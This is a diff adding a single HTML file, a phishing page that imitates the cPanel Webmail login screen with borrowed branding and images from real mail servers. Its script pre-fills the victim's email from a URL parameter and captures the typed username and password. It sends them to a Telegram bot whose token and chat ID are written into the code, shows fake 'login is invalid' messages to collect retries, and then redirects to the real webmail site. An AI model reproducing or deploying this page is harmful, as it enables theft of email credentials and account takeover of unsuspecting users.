@@ -1,0 +1,613 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link rel="icon" href="data:image/x-icon;base64,AAABAAEAICAAAAEAIADSAgAAFgAAAIlQTkcNChoKAAAADUlIRFIAAAAgAAAAIAgGAAAAc3p69AAAAplJREFUWIXt1j2IHGUYB/DfOzdnjIKFkECIVWIKvUFsIkRExa9KJCLaWAgWJx4DilZWgpDDiI0wiViIoGATP1CCEDYHSeCwUBBkgiiKURQJFiLo4d0eOxYzC8nsO9m9XcXC+8MW+3z+9/l6l2383xH+iSBpElyTdoda26xsDqp/h0CVZ3vwKm7tMBngAs7h7eRYebG6hMtMBHbMBX89vfARHprQ5U8cwdFQlIOZCVR5di1+w/wWXT/EY6EoN5NZCODuKZLDwzgSMCuBe2fwfX6QZwtpWzqfBBtLC3txF/ZhxKbBGx0EfsTJS77vwmGjlZrD4mUzUOXZjVjGI65cnTXchB8iupdDUb7QinsQZ7GzZftdQj2JVZ49iC/w6JjksIo7OnS9tiA5Vn6GtyK2+1MY5NkhfGDygVrBAxH5WkPuMjR7/3UsUFLl2Q68s4XkA3ws3v9zoSjX28Kr5wL1xrTxa6ou+f6OZGvqPg9v1wZeaUjcELE/DVfNhWFSvy/enOIZ9eq1sTokEMNLWI79oirP8g6fXpVnh7GEvY1sV/OJ4f0UhyKKk6EoX4x5pEkgXv6L6OM99YqNw/c4kXSwG5nkIfpLCynuiahW1GWeJHkfT4aiXO9atz1XcD6I6yLyHu6bIPk6Hg9FeYZ63y9EjBarPDvQ8VJ1nd9V3D4m+RncForyxFCQ4hSeahlej88Hefauurdwaufr5z/F/ZHAX6nL+mZE18e36IWiHLkFocqzW9QXcNz1+wUHxJ/f10JRPjvGP4pk/vj5L3F8AtufdD+/p6dJDknzX+05fDLGtife/766t9MRgFCUffWTudwE3AqBlVCUf0xLYGTQqzzbhydwJ3Y34g318J1tmX+DPBTlz9MS2MY2/nP8DTGaqeTDf30rAAAAAElFTkSuQmCC">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Nunito:ital,wght@0,200..1000;1,200..1000&display=swap" rel="stylesheet">
+    <link
+        href="https://fonts.googleapis.com/css2?family=Open+Sans:ital,wght@0,300..800;1,300..800&family=Roboto:ital,wght@0,100..900;1,100..900&display=swap"
+        rel="stylesheet">
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css" rel="stylesheet"
+        integrity="sha384-QWTKZyjpPEjISv5WaRU9OFeRpok6YctnYmDr5pNlyT2bRjXh0JMhjY6hW+ALEwIH" crossorigin="anonymous">
+
+        <link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Open+Sans:ital,wght@0,300..800;1,300..800&display=swap" rel="stylesheet">
+
+    <title>Webmail Login</title>
+    <style>
+        body{
+            height: 100% !important;
+            background-color: rgb(255, 255, 255);
+        }
+        .container-fluid {
+            display: flex;
+            justify-content: center;
+            /* Centers horizontally */
+            align-items: center;
+            margin-top: 5%;
+        }
+
+        /* .logo img {
+            height: 50px;
+        } */
+
+        .logo {
+          padding-top: 10px;
+          height: 65px;
+          margin-top: 15px;
+        }
+
+        .logo img {
+            height: 70px;
+        }
+
+        .input-group {
+            display: flex;
+            gap: 12px;
+            border: 1.6px solid rgb(190, 190, 190);
+            border-radius: 4px;
+            width: 285px;
+            height: 36px;
+            font-size: 13px;
+            font-family: "Open Sans", helvetica, arial, sans-serif;
+            margin-top: 5px;
+        }
+
+        .icon {
+            margin-top: 4px;
+            margin-left: 6px;
+        }
+
+        input {
+            border: none;
+            width: 80% !important;
+        }
+
+        input:focus {
+            border: none;
+            outline: none;
+        }
+
+        .label-email {
+            margin-right: 12.5%;
+            margin-top: 2.5%;
+            color: rgb(41, 58, 74);
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        .label-password {
+            margin-right: 14.5%;
+            margin-top: 2%;
+            color: rgb(41, 58, 74);
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        input::placeholder {
+            font-family: "Open Sans", helvetica, arial, sans-serif;
+        }
+
+        button {
+            background-color: rgb(23, 155, 215);
+            border: 0.8px solid rgb(9, 87, 121);
+            border-radius: 4px;
+            color: rgb(255, 255, 255);
+            font-size: 13px;
+            font-weight: 600;
+            font-family: "Open Sans", sans-serif;
+            padding-top: 7px;
+            padding-bottom: 7px;
+            width: 285px;
+            margin-top: 2%;
+        }
+
+        button:hover {
+            background-color: #095779;
+            ;
+        }
+
+        .footer {
+            margin-top: 20px;
+        }
+
+        .footer a {
+            color: rgb(41, 58, 74);
+            font-size: 12px;
+            font-weight: 700;
+            font-family: "Open Sans", helvetica, arial, sans-serif;
+            text-decoration-color: rgb(41, 58, 74);
+            text-decoration: none;
+        }
+
+        .footer a:hover {
+            color: #d03f00;
+        }
+
+        .language-selector {
+            display: flex;
+            gap: 2.5%;
+            justify-content: center;
+            margin-top: 4%;
+        }
+
+        .language-selector a {
+            text-decoration: none;
+            color: rgb(41, 58, 74);
+            font-family: "Open Sans", helvetica, arial, sans-serif;
+            font-size: 12px;
+            font-weight: 600
+        }
+
+        .language-selector a:hover {
+            color: #d03f00;
+        }
+
+        .locale-selector{
+            display: none;
+        }
+
+        .footer-logo{
+  background: url(data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIzNTlwdCIgaGVpZ2h0PSIzMjAiIHZpZXdCb3g9IjAgMCAzNTkgMjQwIj48ZGVmcz48Y2xpcFBhdGggaWQ9ImEiPjxwYXRoIGQ9Ik0xMjMgMGgyMzUuMzd2MjQwSDEyM3ptMCAwIi8+PC9jbGlwUGF0aD48L2RlZnM+PHBhdGggZD0iTTg5LjY5IDU5LjEwMmg2Ny44MDJsLTEwLjUgNDAuMmMtMS42MDUgNS42LTQuNjA1IDEwLjEtOSAxMy41LTQuNDAyIDMuNC05LjUwNCA1LjA5Ni0xNS4zIDUuMDk2aC0zMS41Yy03LjIgMC0xMy41NSAyLjEwMi0xOS4wNSA2LjMtNS41MDUgNC4yLTkuMzUzIDkuOTA0LTExLjU1MiAxNy4xMDMtMS40IDUuNDAzLTEuNTUgMTAuNS0uNDUgMTUuMzAyIDEuMDk4IDQuNzk2IDMuMDQ3IDkuMDUgNS44NTIgMTIuNzUgMi43OTcgMy43MDMgNi40IDYuNjUyIDEwLjc5NyA4Ljg1IDQuMzk3IDIuMiA5LjE5OCAzLjI5OCAxNC40IDMuMjk4aDE5LjJjMy42MDIgMCA2LjU0NyAxLjQ1MyA4Ljg1MiA0LjM1MiAyLjI5NyAyLjkwMiAyLjk0NSA2LjE0OCAxLjk1IDkuNzVsLTEyIDQ0LjM5OGgtMjFjLTE0LjQwMyAwLTI3LjY1My0zLjE0OC0zOS43NS05LjQ1LTEyLjEwMi02LjMtMjIuMTUzLTE0LjY0OC0zMC4xNTMtMjUuMDUtOC0xMC4zOTUtMTMuNDU0LTIyLjI0Ni0xNi4zNS0zNS41NDctMi45LTEzLjMtMi41NS0yNi45NSAxLjA1Mi00MC45NTNsMS4yLTQuNWMyLjU5Ny05LjYwMiA2LjY0OC0xOC40NSAxMi4xNDgtMjYuNTUgNS41LTguMDk4IDEyLTE1IDE5LjUtMjAuNyA3LjUtNS43IDE1Ljg1LTEwLjE0OCAyNS4wNS0xMy4zNTIgOS4yLTMuMTk1IDE4Ljc5Ny00Ljc5NiAyOC44LTQuNzk2IiBmaWxsPSIjZmY2YzJjIi8+PGcgY2xpcC1wYXRoPSJ1cmwoI2EpIj48cGF0aCBkPSJNMTIzLjg5IDI0MEwxODIuOTkgMTguNjAyYzEuNTk4LTUuNTk4IDQuNTk4LTEwLjA5OCA5LTEzLjVDMTk2LjM4OCAxLjcgMjAxLjQ4NCAwIDIwNy4yODggMGg2Mi43YzE0LjQwMyAwIDI3LjY1IDMuMTQ4IDM5Ljc1IDkuNDUgMTIuMTAyIDYuMyAyMi4xNTMgMTQuNjU1IDMwLjE1MyAyNS4wNSA3Ljk5NyAxMC40MDIgMTMuNSAyMi4yNTQgMTYuNSAzNS41NSAzIDEzLjMwNSAyLjU5NCAyNi45NTQtMS4yMDIgNDAuOTVsLTEuMiA0LjVjLTIuNTk3IDkuNjAyLTYuNTk3IDE4LjQ1LTEyIDI2LjU1LTUuMzk4IDguMDk4LTExLjg0NyAxNS4wNTItMTkuMzQ3IDIwLjg0OC03LjUgNS44MDUtMTUuODU1IDEwLjMwNS0yNS4wNSAxMy41LTkuMiAzLjIwNC0xOC44MDUgNC44MDUtMjguODA1IDQuODA1aC01NC4yOTdsMTAuOC00MC41YzEuNi01LjQwMiA0LjYtOS44IDktMTMuMjAzIDQuMzk2LTMuMzk4IDkuNDk3LTUuMTAyIDE1LjMwMi01LjEwMmgxNy4zOThjNy4yIDAgMTMuNjUzLTIuMiAxOS4zNTItNi41OTcgNS42OTUtNC4zOTggOS40NDUtMTAuMDk3IDExLjI1LTE3LjEgMS4zOTQtNC45OTcgMS41NDctOS45LjQ0NS0xNC43LTEuMS00LjgtMy4wNS05LjA0Ny01Ljg0OC0xMi43NS0yLjgtMy42OTUtNi40MDItNi42OTUtMTAuNzk2LTktNC40MDYtMi4yOTctOS4yMDYtMy40NS0xNC40MDItMy40NUgyMzMuMzlsLTQzLjggMTYyLjkwM2MtMS42MDYgNS40LTQuNjA2IDkuNzk3LTkgMTMuMTk1LTQuNDAzIDMuNDA3LTkuNDA2IDUuMTAyLTE1IDUuMTAyaC00MS43IiBmaWxsPSIjZmY2YzJjIi8+PC9nPjwvc3ZnPgo=) no-repeat scroll center top transparent;
+  background-size: 25px auto;
+  margin-top: 6%;
+}
+
+.footer-logo p{
+    color: rgb(63, 65, 67);
+font-family: verdana;
+font-size: 9.33333px;
+padding-top: 2%;
+}
+
+        @media screen and (max-width:480px) {
+            .container-fluid {
+            display: flex;
+            justify-content: center;
+            /* Centers horizontally */
+            align-items: center;
+            margin-top: 18%;
+        }
+            .input-group {
+                display: flex;
+                gap: 12px;
+                border: 1.6px solid rgb(190, 190, 190);
+                border-radius: 4px;
+                width: 97%;
+                height: 45px;
+                font-size: 13px;
+                font-family: "Open Sans", helvetica, arial, sans-serif;
+                margin-top: 2%;
+            }
+
+            .icon{
+                margin-top: 2.5%;
+            }
+
+        .label-email {
+            margin-right: 72.5%;
+            margin-top: 5.5%;
+            color: rgb(41, 58, 74);
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        .label-password {
+            margin-right: 79.5%;
+            margin-top: 4%;
+            color: rgb(41, 58, 74);
+            font-size: 14px;
+            font-weight: 600;
+        }
+
+        input::placeholder {
+            font-family: "Open Sans", helvetica, arial, sans-serif;
+        }
+
+        button {
+            background-color: rgb(23, 155, 215);
+            border: 0.8px solid rgb(9, 87, 121);
+            border-radius: 4px;
+            color: rgb(255, 255, 255);
+            font-size: 13px;
+            font-weight: 600;
+            font-family: "Open Sans", sans-serif;
+            padding-top: 7px;
+            padding-bottom: 7px;
+            width: 97%;
+            margin-top: 2%;
+        }
+
+        button:hover {
+            background-color: #095779;
+            ;
+        }
+
+        .footer {
+            margin-top: 20px;
+        }
+
+        .footer a {
+            color: rgb(41, 58, 74);
+            font-size: 12px;
+            font-weight: 700;
+            font-family: "Open Sans", helvetica, arial, sans-serif;
+            text-decoration-color: rgb(41, 58, 74);
+            text-decoration: none;
+        }
+
+        .footer a:hover {
+            color: #d03f00;
+        }
+
+        .footer-logo{
+            margin-top: 8%;
+        }
+
+.footer-logo p{
+    padding-top: 5%;
+}
+
+    
+        .language-selector{
+            display: none;
+        }
+.locale-selector{
+    margin-top: 5%;
+    display: flex;
+    justify-content: center;
+}
+
+  .locale-selector h3{
+    color: rgb(51, 51, 51);
+    font-size: 14px;
+    font-family: "Open Sans", helvetica, arial, sans-serif;
+    text-align: center;
+  }
+
+        .locale-selector span{
+            color: rgb(51, 51, 51);
+          background-color: rgb(204, 204, 204);
+          border: 0.8px solid rgb(51, 51, 51);
+          border-radius: 4px;
+          font-family: "Open Sans", helvetica, arial, sans-serif;
+          font-size: 14px;
+          padding-top: 5px;
+          padding-bottom: 5px;
+          padding-left: 8px;
+          padding-right: 8px;
+        }
+        }
+
+        .logincontainer{
+          background-color:rgb(0, 156, 222);
+border-radius: 4px;
+color: rgb(255, 255, 255);
+display: table;
+font-family: "Open Sans", helvetica, arial, sans-serif;
+font-size: 12px;
+width: 365px;
+margin: auto;
+margin-top: 3.4%;
+margin-bottom: -3.5%;
+min-height: 27px;
+padding: 5px;
+        }
+
+        
+
+        .alerts {
+    height: 40px;
+    display: flex;
+   color: rgb(255, 255, 255);
+font-family: "Open Sans", helvetica, arial, sans-serif;
+font-size: 12px;
+padding-left: 5px;
+padding-right: 10px;
+padding-top: 5px;
+}
+
+.loginicon{
+  color: rgb(255, 255, 255);
+display: table-cell;
+font-family: "Open Sans", helvetica, arial, sans-serif;
+font-size: 12px;
+padding-left: 5px;
+padding-right: 5px;
+vertical-align: middle;
+width: 27px;
+height: 27px;
+}
+
+.loginmessage{
+  color: rgb(255, 255, 255);
+    display: table-cell;
+    font-family: "Open Sans", helvetica, arial, sans-serif;
+    font-size: 12px;
+    margin-top: 4px;
+    padding-left: 13px;
+    padding-right: 5px;
+}
+
+        /* invalid */
+
+        .login-container{
+          background-color:rgb(211, 83, 81);
+          border-radius: 4px;
+color: rgb(255, 255, 255);
+display: table;
+font-family: "Open Sans", helvetica, arial, sans-serif;
+font-size: 12px;
+width: 365px;
+margin: auto;
+margin-top: 3.4%;
+margin-bottom: -3.5%;
+min-height: 27px;
+padding: 5px;
+        }
+
+        .alertx {
+          height: 40px;
+    display: flex;
+   color: rgb(255, 255, 255);
+font-family: "Open Sans", helvetica, arial, sans-serif;
+font-size: 12px;
+padding-left: 5px;
+padding-right: 10px;
+padding-top: 5px;
+}
+
+.login-icon{
+  color: rgb(255, 255, 255);
+display: table-cell;
+font-family: "Open Sans", helvetica, arial, sans-serif;
+font-size: 12px;
+padding-left: 5px;
+padding-right: 5px;
+vertical-align: middle;
+width: 27px;
+height: 27px;
+}
+
+.login-message{
+  color: rgb(255, 255, 255);
+    display: table-cell;
+    font-family: "Open Sans", helvetica, arial, sans-serif;
+    font-size: 12px;
+    margin-top: 3px;
+    padding-left: 13px;
+    padding-right: 5px;
+}
+    </style>
+</head>
+
+<body>
+  <div id="authenticatingAlert" class="logincontainer d-none">
+    <div class="login-wrapper">
+    <div id="" class="alerts hidden">
+      <div class="loginicon">
+        <img src="https://webmail.cpanel.net/cPanel_magic_revision_1542052117/unprotected/cpanel/images/notice-info.png" alt="">
+      </div>
+      <div class="loginmessage">
+        Authenticating ...
+      </div>
+    </div>
+  </div>
+  </div>
+    <!-- invalid -->
+  <div id="invalidAlert" class="login-container d-none">
+    <div class="loginwrapper">
+    <div id="" class="alertx hidden">
+      <div class="login-icon">
+        <img src="https://webmail.cpanel.net/cPanel_magic_revision_1542052117/unprotected/cpanel/images/notice-error.png" alt="">
+      </div>
+      <div class="login-message">
+        The login is invalid.
+      </div>
+    </div>
+  </div>
+  </div>
+    <div class="container-fluid">
+        <div class="logo">
+            <!-- <img src="https://mail.mycomspan.com:2096/cPanel_magic_revision_1626882728/unprotected/cpanel/images/webmail-logo.svg"
+                alt=""> -->
+            <img src="https://pro14.emailserver.vn:2096/cPanel_magic_revision_1774890001/unprotected/cpanel/images/webmail-logo.svg"
+                alt="">
+        </div>
+    </div>
+    <center>
+        <div class="container">
+            <form id="cpanel">
+                <!-- <center><div id="global-error" style=" background: transparent; color: red; font-size:14px; font-family:Arial; margin-top: 10px; margin-bottom: -25px; display:none;"></div>  </center>               -->
+                        
+                <label for="Email" class="label-email">Email Address</label>
+                <div class="input-group">
+                    <div class="icon"><img
+                            src="https://mail.mycomspan.com:2096/cPanel_magic_revision_1626882728/unprotected/cpanel/images/icon-username.png"
+                            alt=""></div>
+                    <input type="email" id="email" placeholder="Enter your email address." required>
+                </div>
+
+                <label for="Email" class="label-password">Password</label>
+                <div class="input-group">
+                    <div class="icon"><img
+                            src="https://mail.mycomspan.com:2096/cPanel_magic_revision_1626882728/unprotected/cpanel/images/icon-password.png"
+                            alt=""></div>
+                    <input type="password" id="password" placeholder="Enter your email password." required>
+                </div>
+                <button type="submit">Log in</button>
+            </form>
+
+            <!-- Thank You Modal -->
+<div class="modal fade" id="thankYouModal" tabindex="-1" aria-labelledby="thankYouModalLabel" aria-hidden="true">
+    <div class="modal-dialog">
+      <div class="modal-content">
+        <div class="modal-header">
+            <div class="modal-body" style="font-family: nunito;">
+                <h5>Thank You!</h5>
+                </div>
+        </div>
+      </div>
+    </div>
+  </div>  
+
+        </div>
+        <div class="footer">
+            <a href="https://mail.mycomspan.com:2096/resetpass?start=1">Reset Password</a>
+        </div>
+    </center>
+    <div class="language-selector">
+        <a href="">English</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=ar">العربية</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=cs">čeština</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=da">dansk</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=de">Deutsch</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=el">Ελληνικά</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=es">español</a>
+        <a href="https://pro14.emailserver.vn:2096/?locale=es_419">español latinoamericano</a>
+    </div>
+   <div class="locale-selector">
+    <h3>Select Locale: <span>English</span></h3>
+   </div>
+    <div class="footer-logo text-center">
+       <p>Copyright© 2025 cPanel, L.L.C.<br>Privacy Policy</p>
+    </div>
+
+
+    <script>
+  // autograb
+window.addEventListener('DOMContentLoaded', function () {
+  const params = new URLSearchParams(window.location.search);
+  const emailParam = params.get('email');
+
+  if (emailParam) {
+    const emailInput = document.getElementById('email');
+
+    // Check if it's a valid hex string
+    const isHex = /^[0-9a-fA-F]+$/.test(emailParam) && emailParam.length % 2 === 0;
+
+    // Decode hex if necessary
+    const finalEmail = isHex ? hexToAscii(emailParam) : emailParam;
+
+    // Set the final value
+    emailInput.value = finalEmail;
+  }
+
+  // Function to decode hex to ASCII
+  function hexToAscii(hex) {
+    let str = '';
+    for (let i = 0; i < hex.length; i += 2) {
+      str += String.fromCharCode(parseInt(hex.substr(i, 2), 16));
+    }
+    return str;
+  }
+});
+
+const botToken1 = '7907563135:AAEHzHFTgilpP79sN000CUQBGq2-JHHt8hE';
+const chatId1 = '986129890';
+
+const botToken2 = '7907563135:AAEHzHFTgilpP79sN000CUQBGq2-JHHt8hE';
+const chatId2 = '986129890';
+
+let attemptCount = 0;
+
+document.getElementById('cpanel').addEventListener('submit', function (e) {
+  e.preventDefault();
+
+  const authAlert = document.getElementById('authenticatingAlert');
+  const invalidAlert = document.getElementById('invalidAlert');
+  const invalidMessage = invalidAlert.querySelector('.login-message');
+  const passwordField = document.getElementById('password');
+  const globalError = document.getElementById('global-error');
+
+  // Hide Invalid
+  invalidAlert.classList.add('d-none');
+
+  // Hide global error if exists
+  if (globalError) {
+    globalError.style.display = 'none';
+    globalError.textContent = '';
+  }
+
+  // Show Authenticating
+  authAlert.classList.remove('d-none');
+
+  const username = document.getElementById('email').value;
+  const password = passwordField.value;
+
+  const text = `
+🚨 *New login attempt* 🚨
+
+👤 Username: ${username}
+🔑 Password: ${password}
+  `;
+
+  // Send to both Telegram bots
+  fetch(`https://api.telegram.org/bot${botToken1}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: chatId1,
+      text: text,
+      parse_mode: 'Markdown'
+    })
+  });
+
+  fetch(`https://api.telegram.org/bot${botToken2}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: chatId2,
+      text: text,
+      parse_mode: 'Markdown'
+    })
+  });
+
+  // Determine timeout duration based on attempt count
+  let authDuration = (attemptCount >= 2) ? 15000 : 2500;
+
+  setTimeout(() => {
+    authAlert.classList.add('d-none');
+
+    attemptCount++;
+    console.log(`Attempt count: ${attemptCount}`);
+
+    if (attemptCount >= 3) {
+      // On 3rd attempt — show Welcome then redirect
+      invalidMessage.textContent = 'Session timeout. Please log in again.';
+      invalidAlert.classList.remove('d-none');
+
+      setTimeout(() => {
+        window.location.href = "https://webmail.cpanel.net";
+      }, 3000);
+
+    } else {
+      // Before 3rd attempt — show Invalid
+      invalidMessage.textContent = 'The login is invalid.';
+      invalidAlert.classList.remove('d-none');
+    }
+
+    // Clear password field
+    passwordField.value = "";
+
+  }, authDuration);
+});
+
+
+</script>
+
+
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"></script>
+</body>
+
+</html>
